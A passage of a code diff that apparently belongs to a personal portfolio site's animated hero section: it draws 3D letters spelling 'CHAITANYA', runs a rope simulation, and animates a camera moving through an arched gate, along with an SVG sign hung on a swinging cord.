+  const load = u => new Promise((ok, no) => new T.TextureLoader().load(u, t => { t.encoding = T.sRGBEncoding; t.anisotropy = 8; ok(t); }, undefined, no));
+  let set = new T.Group(), man, manMat, photo, rope, G = {}, W = 1, H = 1, Zc = 1;
+  scene.add(set);
+
+  /* ---------- letters: every one is a column, a beam or an arch ---------- */
+  function glyph(ch, x, w, b, t, s, bar) {
+    const p = new T.Shape(), R = w / 2, r = R - s, cx = x + R, top = t - R, bot = b + R, PI = Math.PI;
+    const line = a => a.forEach(([X, Y], i) => i ? p.lineTo(X, Y) : p.moveTo(X, Y));
+    if (ch === 'I') line([[x, b], [x + s, b], [x + s, t], [x, t]]);
+    if (ch === 'H') { const m = b + (t - b) * .5, k = s * .46; line([[x, b], [x + s, b], [x + s, m - k], [x + w - s, m - k], [x + w - s, b], [x + w, b], [x + w, t], [x + w - s, t], [x + w - s, m + k], [x + s, m + k], [x + s, t], [x, t]]); }
+    if (ch === 'T') line([[cx - s / 2, b], [cx + s / 2, b], [cx + s / 2, t - s], [x + w, t - s], [x + w, t], [x, t], [x, t - s], [cx - s / 2, t - s]]);
+    if (ch === 'C') {
+      const a = Math.min(w * .5, (t - b - w) * .3);
+      p.moveTo(x + w, top - a); p.lineTo(x + w, top); p.absarc(cx, top, R, 0, PI, false); p.lineTo(x, bot); p.absarc(cx, bot, R, PI, 2 * PI, false);
+      p.lineTo(x + w, bot + a); p.lineTo(x + w - s, bot + a); p.lineTo(x + w - s, bot); p.absarc(cx, bot, r, 0, -PI, true);
+      p.lineTo(x + s, top); p.absarc(cx, top, r, PI, 0, true); p.lineTo(x + w - s, top - a);
+    }
+    if (ch === 'A') {
+      const k = s * .92;
+      line([[x, b], [x + s, b], [x + s, bar], [x + w - s, bar], [x + w - s, b], [x + w, b], [x + w, top]]); p.absarc(cx, top, R, 0, PI, false);
+      p.holes.push(arch(x + s, x + w - s, bar + k, top));
+    }
+    if (ch === 'N') { line([[x, b], [x + s, b], [x + s, top]]); p.absarc(cx, top, r, PI, 0, true); p.lineTo(x + w - s, b); p.lineTo(x + w, b); p.lineTo(x + w, top); p.absarc(cx, top, R, 0, PI / 2, false); p.lineTo(x, t); }
+    if (ch === 'Y') {
+      const cy = t - Math.max((t - b) * .27, R * .35), q = Math.asin(s / 2 / R);
+      p.moveTo(x, t); p.lineTo(x, cy); p.absarc(cx, cy, R, PI, 1.5 * PI - q, false); p.lineTo(cx - s / 2, b); p.lineTo(cx + s / 2, b);
+      p.absarc(cx, cy, R, 1.5 * PI + q, 2 * PI, false); p.lineTo(x + w, t); p.lineTo(x + w - s, t); p.lineTo(x + w - s, cy); p.absarc(cx, cy, r, 0, -PI, true); p.lineTo(x + s, t);
+    }
+    return p;
+  }
+  function arch(x0, x1, y0, top) { const h = new T.Path(), r = (x1 - x0) / 2; h.moveTo(x0, y0); h.lineTo(x1, y0); h.lineTo(x1, top); h.absarc((x0 + x1) / 2, top, r, 0, Math.PI, false); h.lineTo(x0, y0); return h; }
+
+  function layout(w, h, topPx) {
+    const m = w < 600 ? 16 : 28, wide = w / h > 1.12 && w >= 600, g = .42, foot = wide ? 26 : 20;
+    const yT = h / 2 - topPx, yB = -h / 2 + foot, out = [];
+    const row = (word, ws, x0, x1, b, t, gate) => {
+      const u = (x1 - x0) / (ws.reduce((a, c) => a + c, 0) + g * (ws.length - 1)); let x = x0;
+      [...word].forEach((ch, i) => { out.push({ ch, x, w: ws[i] * u, b, t, s: u, gate: i === gate }); x += (ws[i] + g) * u; });
+      return u;
+    };
+    let u, lean;
+    if (wide) { u = row('CHAITANYA', [3.4, 3.5, 3.7, 1, 3, 4.7, 3.6, 3.6, 3.7], -w / 2 + m, w / 2 - m, yB, yT, 5); lean = out[3]; }
+    else {
+      const sum = 3 + 3.6 + 3.5 + 3.5 + 4.9 + 4 * g, a = (sum - 1 - 3 * g) / 3, gap = 14, hh = yT - yB;
+      const cut = yT - Math.max(hh * .34, (w - 2 * m) / sum * a * .5 + 46);
+      row('CHAI', [a * .96, a, a * 1.04, 1], -w / 2 + m, w / 2 - m, cut, yT, -1);
+      u = row('TANYA', [3, 3.6, 3.5, 3.5, 4.9], -w / 2 + m, w / 2 - m, yB, cut - gap, 4); lean = out[8];
+    }
+    return { out, u, lean, wide, yT, yB };
+  }
+
+  function resize(w, h, topPx) {
+    W = w; H = h; Zc = h / 2 / th;
+    const dpr = Math.min(window.devicePixelRatio || 1, w < 700 ? 2 : 1.75);
+    gl.setPixelRatio(dpr); gl.setSize(w, h, false);
+    set.traverse(o => { o.geometry && o.geometry.dispose(); o.userData.own && o.userData.own.dispose(); }); scene.remove(set); set = new T.Group(); scene.add(set);
+    const { out, u, lean, wide, yT, yB } = layout(w, h, topPx), D = Math.max(12, u * .95), k = (Zc - D) / Zc;
+    let niche;
+    const shapes = out.map(o => {
+      const hh = o.t - o.b, rad = o.w / 2;
+      // the gate's crossbar sits low, so its window is tall enough to stand in
+      const bar = (o.b + hh * (o.gate ? .43 : .4)) * k;
+      const s = glyph(o.ch, o.x * k, o.w * k, o.b * k, o.t * k, o.s * k, bar);
+      if (o.gate) niche = { x0: (o.x + o.s) * k, x1: (o.x + o.w - o.s) * k, y0: bar + o.s * k * .92, top: (o.t - rad) * k, r: (rad - o.s) * k };
+      return s;
+    });
+    const bev = Math.min(1.6, u * .05);
+    const body = new T.Mesh(new T.ExtrudeGeometry(shapes, { depth: D - bev, bevelEnabled: true, bevelThickness: bev, bevelSize: bev, bevelOffset: -bev, bevelSegments: 2, curveSegments: 28 }), white);
+    body.castShadow = body.receiveShadow = true; set.add(body);
+
+    // the wall, with one real opening
+    const X = w * 1.6, Y = h * 1.6, ws = new T.Shape([[-X, -Y], [X, -Y], [X, Y], [-X, Y]].map(a => new T.Vector2(...a)));
+    ws.holes.push(arch(niche.x0, niche.x1, niche.y0, niche.top));
+    const wall = new T.Mesh(new T.ShapeGeometry(ws, 28), wallM); wall.receiveShadow = true; set.add(wall);
+
+    // soft contact shade where letters meet the wall
+    const c = document.createElement('canvas'), sc = .5; c.width = w * sc; c.height = h * sc; const x = c.getContext('2d');
+    x.filter = `blur(${Math.round(u * .3 * sc)}px)`; x.fillStyle = '#000'; x.setTransform(sc, 0, 0, -sc, w * sc / 2, h * sc / 2);
+    shapes.forEach(s => { x.beginPath(); const P = s.extractPoints(16); [P.shape, ...P.holes].forEach(q => q.forEach((p, i) => i ? x.lineTo(p.x, p.y) : x.moveTo(p.x, p.y))); x.fill('evenodd'); });
+    const ao = new T.CanvasTexture(c), am = new T.Mesh(new T.PlaneGeometry(w, h), new T.MeshBasicMaterial({ map: ao, transparent: true, opacity: .5, depthWrite: false })); am.position.z = .4; am.userData.own = ao; set.add(am);
+
+    // tunnel through the wall
+    const tun = u * 2.2, pts = arch(niche.x0, niche.x1, niche.y0, niche.top).getPoints(28), pos = [], ix = [];
+    pts.forEach((p, i) => { pos.push(p.x, p.y, 1, p.x, p.y, -tun); if (i) { const a = i * 2; ix.push(a - 2, a - 1, a, a - 1, a + 1, a); } });
+    const tg = new T.BufferGeometry(); tg.setAttribute('position', new T.Float32BufferAttribute(pos, 3)); tg.setIndex(ix); tg.computeVertexNormals();
+    const tm = new T.Mesh(tg, jamb); tm.receiveShadow = true; set.add(tm);
+
+    // the photograph beyond it: placed so its arch lines up with the letter's arch
+    const L = Zc * .36, nw = niche.x1 - niche.x0, ncx = (niche.x0 + niche.x1) / 2, ncy = (niche.y0 + niche.top + niche.r) / 2;
+    const f = (Zc + L) / Zc, visW = W * L / Zc, visH = H * L / Zc;
+    const pw = Math.max(nw * .9 * f / (328 / 1412), visW * 1.03, visH * (wide ? 1.32 : 1.6) * 1412 / 1882), ph = pw * 1882 / 1412;
+    const px = pw / 1412, half = (niche.top + niche.r - niche.y0) / 2 * f / px, A = { x: 704, y: Math.min(1215, 1850 - half) };
+    const pg = new T.PlaneGeometry(pw * 1.8, ph * 1.8), uv = pg.attributes.uv;
+    for (let i = 0; i < uv.count; i++) uv.setXY(i, (uv.getX(i) - .5) * 1.8 + .5, (uv.getY(i) - .5) * 1.8 + .5);
+    photo = new T.Mesh(pg, new T.MeshBasicMaterial({ map: tex.gate }));
+    photo.position.set(ncx * f + (706 - A.x) * px, ncy * f + (A.y - 941) * px, -L); set.add(photo);
+    const onPhoto = (sx, sy) => new T.Vector3(photo.position.x + (sx - 706) * px, photo.position.y + (941 - sy) * px, -L + .5);
+
+    // him, leaning on a column
+    const zf = D + u * .95, kf = (Zc - zf) / Zc, headTop = wide ? yT - Math.max(u * 1.75, 58) : lean.t - Math.max(u * 1.9, 46);
+    const seen = wide ? 985 : 850, mh = (headTop + H / 2) / seen * 1065, mw = mh * 500 / 1065;
+    man = new T.Mesh(new T.PlaneGeometry(mw * kf, mh * kf), manMat);
+    const right = lean.x + (wide ? u * .55 : u * .42);              // his shoulder overlaps the column a little
+    man.position.set((right - mw * (468 / 500 - .5)) * kf, (headTop + mh * 16 / 1065 - mh / 2) * kf, zf);
+    man.castShadow = true; man.renderOrder = 1; man.customDepthMaterial = opt.depth; set.add(man);
+
+    // light
+    const span = Math.hypot(W, H) * .56, sc2 = sun.shadow.camera; sc2.left = -W * .62; sc2.right = W * .62; sc2.top = H * .66; sc2.bottom = -H * .66; sc2.near = 10; sc2.far = 4000; sc2.updateProjectionMatrix();
+    const ms = W * dpr > 1700 && matchMedia('(pointer:fine)').matches ? 4096 : 2048; if (sun.shadow.mapSize.x !== ms) { sun.shadow.mapSize.set(ms, ms); sun.shadow.map && sun.shadow.map.dispose(); sun.shadow.map = null; }
+    sun.shadow.bias = -.0006; sun.shadow.normalBias = .8; sun.shadow.radius = 2;
+
+    G = { D, u, niche, ncx, ncy, L, f, pw, ph, px, onPhoto, zf, kf, wide, span };
+    buildRope(mw, mh, kf); placeSun(); dirty = true;
+  }
+
+  /* ---------- the thread: a small rope simulation ---------- */
+  const N = 34, RAD = 6; let P = [], rest = 1, slack = 1, hold = null, tagI = 17, grab = null, wind = 0;
+  function buildRope(mw, mh, kf) {
+    const a = new T.Vector3(man.position.x + (248 / 500 - .5) * mw * kf, man.position.y + (.5 - 611 / 1065) * mh * kf, G.zf + 3);
+    const b = new T.Vector3(G.ncx, G.niche.y0 + 3, G.D + 2);
+    // long enough to droop, short enough that the tag always hangs inside the screen
+    hold = { a, b }; const d = a.distanceTo(b), mx = a.x * .48 + b.x * .52, my = Math.max((-H / 2 + (G.wide ? 92 : 88)) * kf, Math.min(a.y, b.y) - d * .8);
+    const la = Math.hypot(mx - a.x, my - a.y), lb = Math.hypot(b.x - mx, b.y - my); rest = (la + lb) * 1.02 / (N - 1); tagI = Math.max(6, Math.min(N - 7, Math.round((N - 1) * la / (la + lb))));
+    P = Array.from({ length: N }, (_, i) => { const t = i / (N - 1), v = a.clone().lerp(b, t); v.y -= Math.sin(Math.PI * t) * d * .3; return { p: v, o: v.clone() }; });
+    const seg = N * 3, geo = new T.BufferGeometry(), idx = [];
+    geo.setAttribute('position', new T.BufferAttribute(new Float32Array((seg + 1) * RAD * 3), 3)); geo.setAttribute('normal', new T.BufferAttribute(new Float32Array((seg + 1) * RAD * 3), 3)); geo.setAttribute('uv', new T.BufferAttribute(new Float32Array((seg + 1) * RAD * 2), 2));
+    for (let i = 0; i < seg; i++) for (let j = 0; j < RAD - 1; j++) { const q = i * RAD + j; idx.push(q, q + 1, q + RAD, q + 1, q + RAD + 1, q + RAD); }
+    geo.setIndex(idx); rope = new T.Mesh(geo, ropeM); rope.castShadow = true; rope.frustumCulled = false; rope.renderOrder = 2; rope.userData.seg = seg; set.add(rope);
+  }
+  function step(dt) {
+    if (!P.length) return 0; const g = -1500 * dt * dt; let mv = 0;
+    for (let i = 1; i < N - 1; i++) { const q = P[i], vx = (q.p.x - q.o.x) * .98, vy = (q.p.y - q.o.y) * .98; q.o.copy(q.p); q.p.x += vx + wind * dt * dt * Math.sin(i * .5); q.p.y += vy + g * (i === tagI ? 1.0 : 1); mv += Math.abs(vx) + Math.abs(vy); }
+    P[0].p.copy(hold.a); P[N - 1].p.copy(hold.b); const len = rest * slack;
+    for (let k = 0; k < 40; k++) {
+      for (let i = 0; i < N - 1; i++) {
+        const a = P[i].p, b = P[i + 1].p, dx = b.x - a.x, dy = b.y - a.y, d = Math.hypot(dx, dy) || 1, e = (d - len) / d;
+        const ma = i === 0 ? 0 : (i === tagI ? .12 : 1), mb = i + 1 === N - 1 ? 0 : (i + 1 === tagI ? .12 : 1), s = ma + mb || 1;
+        a.x += dx * e * ma / s; a.y += dy * e * ma / s; b.x -= dx * e * mb / s; b.y -= dy * e * mb / s;
+      }
+      if (grab) { P[tagI].p.x = grab.x; P[tagI].p.y = grab.y; }
+      P[0].p.copy(hold.a); P[N - 1].p.copy(hold.b);
+    }
+    for (let i = 0; i < N; i++) { const t = i / (N - 1); P[i].p.z = hold.a.z + (hold.b.z - hold.a.z) * t + Math.sin(Math.PI * t) * 5; }
+    wind *= .96; return mv;
+  }
+  const curve = new T.CatmullRomCurve3([], false, 'centripetal'), v1 = new T.Vector3(), v2 = new T.Vector3();
+  function drawRope() {
+    const seg = rope.userData.seg, pos = rope.geometry.attributes.position, nor = rope.geometry.attributes.normal, uv = rope.geometry.attributes.uv, base = Math.max(1.5, Math.min(2.6, W / 480));
+    const sill = new T.Vector3(G.ncx, G.niche.y0 + 2.4, -4), hands = sill.clone().lerp(G.onPhoto(705, 1372), 1 - ease((camT - .3) / .22));
+    ropeM.opacity = 1 - ease((camT - .5) / .16); rope.visible = ropeM.opacity > .01; if (!rope.visible) return;
+    curve.points = [...P.map(q => q.p), sill, sill.clone().lerp(hands, .4).add(new T.Vector3(0, -G.niche.r * .1, 0)), hands]; let u = 0;
+    for (let i = 0; i <= seg; i++) {
+      const t = i / seg; curve.getPoint(t, v1); curve.getPoint(Math.min(1, t + .004), v2); if (t > .995) { curve.getPoint(t - .004, v2); v2.sub(v1).negate(); } else v2.sub(v1);
+      const rad = Math.min(base, Math.max(.02, base * 1.15 * (cam.position.z - v1.z) / Zc)), l = Math.hypot(v2.x, v2.y) || 1, nx = -v2.y / l, ny = v2.x / l; if (i) u += v1.distanceTo(drawRope.last) / (rad * 7); drawRope.last = (drawRope.last || new T.Vector3()).copy(v1);
+      for (let j = 0; j < RAD; j++) { const a = Math.PI * (j / (RAD - 1)), c = Math.cos(a), s = Math.sin(a), q = i * RAD + j; pos.setXYZ(q, v1.x + nx * c * rad, v1.y + ny * c * rad, v1.z + s * rad); nor.setXYZ(q, nx * c, ny * c, s); uv.setXY(q, u, j / (RAD - 1)); }
+    }
+    pos.needsUpdate = nor.needsUpdate = uv.needsUpdate = true; rope.geometry.computeBoundingSphere();
+  }
+
+  /* ---------- sun and camera ---------- */
+  let sunT = 0, dirty = true, camT = 0;
+  const ease = t => t < 0 ? 0 : t > 1 ? 1 : t * t * (3 - 2 * t), mix = (a, b, t) => a + (b - a) * t;
+  function placeSun() {
+    const e = 1 - Math.pow(1 - sunT, 3), x = mix(-2.6, -.72, e), y = mix(.12, .78, e), n = Math.hypot(x, y, 1);
+    sun.position.set(x / n * 1800, y / n * 1800, 1800 / n); sun.intensity = mix(.1, 1.02, e); amb.intensity = mix(.1, .36, e); dirty = true;
+  }
+  const eye = { x: 0, y: 0 };
+  function render(t) {
+    if (!photo) return; const e = ease(t); camT = e;
+    const zEnd = -G.u * 2.4, z = mix(Zc, zEnd, e), a = ease((Zc - z) / (Zc - G.u * 4)), past = ease((G.u * 5 - z) / (G.u * 7.4));
+    const endY = G.onPhoto(704, opt.focus ? opt.focus(W, H, G) : 960).y;
+    const x = mix(G.ncx * a, G.ncx * G.f, past), y = mix(G.ncy * a, endY, past), mx = eye.x * (1 - e), my = eye.y * (1 - e);
+    cam.position.set(x + mx, y + my, z);
+    const n = 2, tw = th * W / H; cam.projectionMatrix.makePerspective(n * (-tw - mx / Zc), n * (tw - mx / Zc), n * (th - my / Zc), n * (-th - my / Zc), n, 9000); cam.projectionMatrixInverse.copy(cam.projectionMatrix).invert();
+    cam.updateMatrixWorld(); drawRope(); if (e < .75) gl.shadowMap.needsUpdate = true;
+    gl.render(scene, cam); dirty = false;
+  }
+  const project = v => { v1.copy(v).project(cam); return { x: (v1.x + 1) * W / 2, y: (1 - v1.y) * H / 2 }; };
+
+  const tex = {};
+  const ready = Promise.all([load(opt.base + 'chaitanya-leaning.webp'), load(opt.base + 'gate.webp')]).then(([m, g]) => {
+    tex.man = m; tex.gate = g; manMat = new T.MeshBasicMaterial({ map: m, transparent: true, alphaTest: .02, depthWrite: false });
+    opt.depth = new T.MeshDepthMaterial({ depthPacking: T.RGBADepthPacking, map: m, alphaTest: .5 });
+  });
+  return {
+    ready, resize, step, render, project, eye,
+    sun: t => { sunT = t; placeSun(); }, slack: v => { slack = v; }, push: v => { wind = v; },
+    grab: g => { grab = g; }, tag: () => P[tagI] && P[tagI].p, tagAngle: () => { const a = P[tagI - 1].p, b = P[tagI + 1].p; return Math.atan2(b.y - a.y, b.x - a.x); },
+    toWorld: (px, py) => ({ x: (px - W / 2) * G.kf, y: (H / 2 - py) * G.kf }), geo: () => G, get dirty() { return dirty; }, gl
+  };
+}
+
+/* ======================================================================
+   Small helpers
+   ====================================================================== */
+const $ = (s, p = document) => p.querySelector(s), $$ = (s, p = document) => [...p.querySelectorAll(s)];
+const clamp = (v, a = 0, b = 1) => v < a ? a : v > b ? b : v, ease = t => { t = clamp(t); return t * t * (3 - 2 * t); }, mix = (a, b, t) => a + (b - a) * t;
+const calm = matchMedia('(prefers-reduced-motion:reduce)').matches;
+const NS = 'http://www.w3.org/2000/svg';
+const el = (n, a = {}, p) => { const e = document.createElementNS(NS, n); for (const k in a) e.setAttribute(k, a[k]); if (p) p.append(e); return e; };
+const random = seed => () => { seed |= 0; seed = seed + 0x6D2B79F5 | 0; let t = Math.imul(seed ^ seed >>> 15, 1 | seed); t = t + Math.imul(t ^ t >>> 7, 61 | t) ^ t; return ((t ^ t >>> 14) >>> 0) / 4294967296; };
+
+// a smooth line through points
+function spline(p, k = .5) {
+  let d = `M${p[0][0].toFixed(1)} ${p[0][1].toFixed(1)}`;
+  for (let i = 0; i < p.length - 1; i++) {
+    const a = p[i - 1] || p[i], b = p[i], c = p[i + 1], e = p[i + 2] || c, f = k / 3 * 2;
+    d += `C${(b[0] + (c[0] - a[0]) * f / 2).toFixed(1)} ${(b[1] + (c[1] - a[1]) * f / 2).toFixed(1)} ${(c[0] - (e[0] - b[0]) * f / 2).toFixed(1)} ${(c[1] - (e[1] - b[1]) * f / 2).toFixed(1)} ${c[0].toFixed(1)} ${c[1].toFixed(1)}`;
+  }
+  return d;
+}
+// the thread in SVG: a red cord with a yellow strand twisted round it, drawn up to any length
+function twist(path, L, w, upTo = L) {
+  const step = w * 2.5, out = []; let d = '';
+  for (let l = step * .5; l < upTo; l += step) {
+    const p = path.getPointAtLength(l), q = path.getPointAtLength(Math.min(L, l + 1)), n = Math.hypot(q.x - p.x, q.y - p.y) || 1, tx = (q.x - p.x) / n * w * .62, ty = (q.y - p.y) / n * w * .62, k = .58;
+    d += `M${(p.x - tx + ty * k).toFixed(1)} ${(p.y - ty - tx * k).toFixed(1)}L${(p.x + tx - ty * k).toFixed(1)} ${(p.y + ty + tx * k).toFixed(1)}`; out.push(d.length);
+  }
+  return { d, out, step };
+}
+function cord(svg, w = 4) {
+  const g = el('g', { fill: 'none' }, svg), a = el('path', { stroke: '#d42a41', 'stroke-width': w }, g), b = el('path', { stroke: '#ffe08c', 'stroke-width': +(w * .46).toFixed(2) }, g);
+  let L = 0, t = null, ys = [];
+  return {
+    g, get len() { return L; },
+    set(d) {
+      a.setAttribute('d', d); L = a.getTotalLength(); t = twist(a, L, w); ys = [];
+      for (let i = 0, top = -1e9; i <= 160; i++) { top = Math.max(top, a.getPointAtLength(L * i / 160).y); ys.push(top); }
+    },
+    draw(l) { l = clamp(l, 0, L); g.style.display = l < 1 ? 'none' : ''; a.style.strokeDasharray = `${l.toFixed(1)} ${L + 99}`; const n = Math.floor(l / t.step) - 1; b.setAttribute('d', n < 0 ? '' : t.d.slice(0, t.out[Math.min(n, t.out.length - 1)])); },
+    toY(y) { if (y <= ys[0]) return 0; for (let i = 1; i <= 160; i++) if (ys[i] >= y) return L * (i - 1 + (y - ys[i - 1]) / Math.max(.01, ys[i] - ys[i - 1])) / 160; return L; }
+  };
+}
+
+/* ======================================================================
+   The gate
+   ====================================================================== */
+const gate = (() => {
+  const sec = $('#top'), stage = $('#stage'), front = $('#front'), pull = $('#pull'), svg = $('#sign'), means = $('#means');
+  let W = 0, H = 0, run = 1, p = 0, H3 = null, on = false, loaded = false, sun = 0, still = 0, born = 0;
+  const SIGN = {"w": 3786, "letters": [{"d": "M687 599Q676 637 650 660Q618 688 558 688Q494 688 466 658Q437 627 437 554V517Q437 474 448 446Q459 419 484 404Q510 390 550 387L597 384V130H36V391H208L253 389V398Q183 418 150 474Q116 530 116 626V647Q116 803 194 880Q271 958 414 958Q495 958 548 936Q600 913 631 872Q662 830 676 774H687V1057H1002V-62H944L748 -567H446V-550L520 -408Q550 -351 582 -305Q613 -259 654 -214Q694 -170 750 -114L743 -105L403 -358H58V-331L247 -187Q296 -149 342 -121Q388 -93 438 -72Q488 -51 548 -36Q607 -21 683 -9V53H687Z", "pins": [[687, 1002]], "bounds": [36, 0, 1002, 1624]}, {"d": "M1710 163H1536Q1332 163 1242 258Q1152 354 1152 527Q1152 645 1180 780Q1207 914 1253 1057H1569Q1523 904 1496 781Q1470 658 1470 570Q1470 495 1498 461Q1525 427 1597 427H1710V1057H2025V-62H1710Z", "pins": [[1710, 2025]], "bounds": [1152, 0, 2025, 1119]}, {"d": "M3381 546Q3368 582 3340 608Q3299 646 3205 646Q3147 646 3110 631Q3074 616 3056 586Q3039 557 3039 514V508Q3121 489 3164 444Q3234 370 3234 220V174Q3234 95 3222 47Q3218 30 3212 14V-62H2896V0H2894Q2895 2 2896 4V20H2903Q2904 23 2905 26Q2916 63 2916 123V154Q2916 205 2902 239Q2889 270 2861 287Q2835 280 2808 276Q2756 270 2688 270H2275L2146 369Q2154 462 2174 549Q2193 636 2224 714Q2255 792 2294 860H2541V533H2738Q2741 728 2831 820Q2924 916 3091 916Q3222 916 3286 863Q3350 810 3370 723H3381V1057H3696V-62H3381Z", "pins": [[3381, 3696], [2896, 3212]], "bounds": [2146, 0, 3696, 1119]}]};
+  const line = cord(svg, 7), shade = el('g', { fill: 'rgba(0,0,0,.42)' }), body = el('g', { fill: '#f6f6f3' }); svg.prepend(shade, body);
+  const L = SIGN.letters.map(o => {
+    const s = el('path', { d: o.d }, shade), b = el('path', { d: o.d, class: 'ltr' }, body), px = o.pins.reduce((a, q) => a + q[0] + q[1], 0) / o.pins.length / 2;
+    const q = { s, b, px, a: 0, v: 0, y: -1.5, w: 0, live: false, o };
+    b.addEventListener('pointerenter', e => { q.v += (e.movementX || 4) > 0 ? -1.6 : 1.6; rest = ''; }); return q;
+  });
+  let S = 1, x0 = 0, y0 = 0;
+  const pins = () => L.flatMap(q => q.o.pins.map(([a, b]) => [x0 + (a + b) / 2 * S, q.live ? clamp(q.y + 1) : 0])).sort((a, b) => a[0] - b[0]);
+  function placeSign() {
+    const maxW = Math.min(W * (W < 700 ? .86 : .62), H * .48 / 1624 * SIGN.w); S = maxW / SIGN.w; x0 = (W - maxW) / 2; y0 = H * .075 + 567 * S + 14;
+    svg.setAttribute('viewBox', `0 0 ${W} ${H}`); hang();
+  }
+  function hang() {
+    const sag = 9 + S * 34; line.set(spline([[-30, y0 - sag * .9], ...pins().map(([x, k]) => [x, y0 + (k - .4) * sag * .6]), [W + 30, y0 - sag * 1.3]], .9));
+  }
+  let rest = '';
+  function swing(dt, q0) {
+    const key = q0.toFixed(5) + W; if (key === rest) return; let moving = false; const order = [.665, .69, .715];
+    L.forEach((q, i) => {
+      const want = q0 > order[i]; if (want !== q.live) { q.live = want; if (want) { q.y = calm ? 0 : -1.15; q.w = 0; q.v = calm ? 0 : (i - 1) * .5 + .8; } }
+      if (q.live && !calm) {
+        q.w += (-q.y * 210 - q.w * 17) * dt; q.y += q.w * dt; q.v += (-q.a * 46 - q.v * 1.7) * dt; q.a += q.v * dt; if (Math.abs(q.w) + Math.abs(q.v) + Math.abs(q.y) > .004) moving = true;
+      }
+      const vis = q.live ? '' : 'none'; q.s.style.display = q.b.style.display = vis;
+      const X = x0 + q.px * S, Y = y0 + q.y * H * .5, t = `rotate(${(q.a * 57.3 * .16).toFixed(2)} ${X.toFixed(1)} ${Y.toFixed(1)}) translate(${x0.toFixed(1)} ${Y.toFixed(1)}) scale(${S.toFixed(5)})`;
+      q.b.setAttribute('transform', t); q.s.setAttribute('transform', `translate(${(S * 74).toFixed(1)} ${(S * 92).toFixed(1)}) ` + t);
+    });
+    if (moving) hang(); else rest = key; line.draw(ease((q0 - .6) / .075) * line.len);
+    const last = L[2], show = q0 > .755; means.classList.toggle('on', show);
+    const mx = x0 + 3538 * S, my = y0 + 1057 * S + 4; means.style.transform = `translate(${Math.min(mx - means.offsetWidth / 2, W - means.offsetWidth - 14)}px,${my}px) rotate(${(last.a * 9 - 2).toFixed(2)}deg)`;
+  }
+
+  function size() {
+    const w = stage.clientWidth, h = stage.clientHeight; if (!w || !h) return false; if (w === W && Math.abs(h - H) < 90) return false;
+    W = w; H = h; run = sec.offsetHeight - H; placeSign();
+    if (H3 && loaded) { H3.resize(W, H, $('#hello').getBoundingClientRect().bottom - stage.getBoundingClientRect().top + 24); for (let i = 0; i < 150; i++) H3.step(1 / 60); still = 0; }
+    return true;
+  }
+  const visSrc = (W, H, G) => (H * (G.L + G.u * 2.4) / (H / 2 / Math.tan(13 * Math.PI / 180))) / G.px;
+  try {
+    H3 = makeHero($('#gl'), { base: 'img/', focus: (W, H, G) => 1020 - .13 * visSrc(W, H, G) });
+    H3.ready.then(() => Promise.race([document.fonts.ready, new Promise(r => setTimeout(r, 1500))])).then(() => { W = 0; loaded = true; size(); on = true; born = performance.now(); H3.sun(calm ? 1 : 0); sun = calm ? 1 : 0; $('#gl').classList.add('on'); pull.style.opacity = 1; }).catch(flat);
+    $('#gl').addEventListener('webglcontextlost', e => { e.preventDefault(); flat(); });
+  } catch (e) { flat(); }
+  function flat() { on = false; H3 = null; document.documentElement.classList.add('flat'); }
+
+  // pulling the thread rides the camera through the arch
+  let ride = null;
+  const stop = () => { ride = null; }; for (const n of ['wheel', 'touchstart', 'keydown', 'pointerdown']) addEventListener(n, stop, { passive: true });
+  function go() {
+    const from = scrollY, to = sec.offsetTop + run * .86; if (calm) return scrollTo(0, to); const t0 = performance.now(), ms = 5200;
+    const me = ride = () => { if (ride !== me) return; const t = clamp((performance.now() - t0) / ms); scrollTo(0, mix(from, to, t < .5 ? 2 * t * t : 1 - Math.pow(-2 * t + 2, 2) / 2)); t < 1 ? requestAnimationFrame(me) : ride = null; }; requestAnimationFrame(me);
+  }
+  let grab = null;
+  pull.addEventListener('pointerdown', e => { if (!H3 || e.button) return; grab = { x: e.clientX, y: e.clientY, far: 0 }; try { pull.setPointerCapture(e.pointerId); } catch (_) {} });
+  pull.addEventListener('pointermove', e => { if (!grab) return; grab.far = Math.max(grab.far, Math.hypot(e.clientX - grab.x, e.clientY - grab.y)); if (grab.far > 5) { const r = stage.getBoundingClientRect(); H3.grab(H3.toWorld(e.clientX - r.left, e.clientY - r.top - 8)); still = 0; } });
+  const drop = () => { if (!grab) return; const far = grab.far; grab = null; H3 && H3.grab(null); still = 0; if (far > 60) setTimeout(go, 60); pull.dataset.far = far; };
+  pull.addEventListener('pointerup', drop); pull.addEventListener('pointercancel', drop);
+  pull.addEventListener('click', e => { e.preventDefault(); if (+(pull.dataset.far || 0) < 60) go(); pull.dataset.far = 0; });
+  let aim = { x: 0, y: 0 }, tagX = 0, tilt = 0;
+  if (matchMedia('(hover:hover) and (pointer:fine)').matches && !calm) stage.addEventListener('pointermove', e => { aim = { x: (e.clientX / W - .5) * 46, y: (.5 - e.clientY / H) * 26 }; if (H3 && p < .2 && !grab) { H3.push(clamp((e.movementX || 0) * 26, -900, 900)); still = 0; } });
+
+  return {
+    size, get p() { return p; },
+    tick(y, dt) {
+      const at = clamp((y - sec.offsetTop) / run); if (y > sec.offsetTop + run + H) { p = at; return; }
+      const goal = calm ? (at < .45 ? 0 : 1) : at; p = calm ? goal : Math.abs(goal - p) < .0003 ? goal : mix(p, goal, 1 - Math.exp(-dt * 8));
+      const f = 1 - ease(p / .075); front.style.opacity = f; front.style.visibility = f < .02 ? 'hidden' : '';
+      swing(dt, p);
+      if (!H3) { stage.classList.toggle('in', p > .45); return; }
+      if (!on) return;
+      if (sun < 1) { sun = clamp((performance.now() - born) / 2600); H3.sun(sun); }
+      H3.eye.x += (aim.x - H3.eye.x) * Math.min(1, dt * 5); H3.eye.y += (aim.y - H3.eye.y) * Math.min(1, dt * 5);
+      const eyeMoves = Math.abs(aim.x - H3.eye.x) + Math.abs(aim.y - H3.eye.y) > .15 && p < .6;
+      H3.slack(1 - .3 * ease(p / .1));
+      let mv = 9; if (p < .5 && still < 40) { mv = 0; for (let i = 0; i < 2; i++) mv = H3.step(1 / 90); still = mv < .5 && !grab ? still + 1 : 0; }
+      const t = clamp(p / .62), key = t.toFixed(5);
+      if (key !== this.key || (p < .5 && still < 40) || eyeMoves || sun < 1 || H3.dirty) { if (key !== this.key) still = Math.min(still, 20); H3.render(t); this.key = key; }
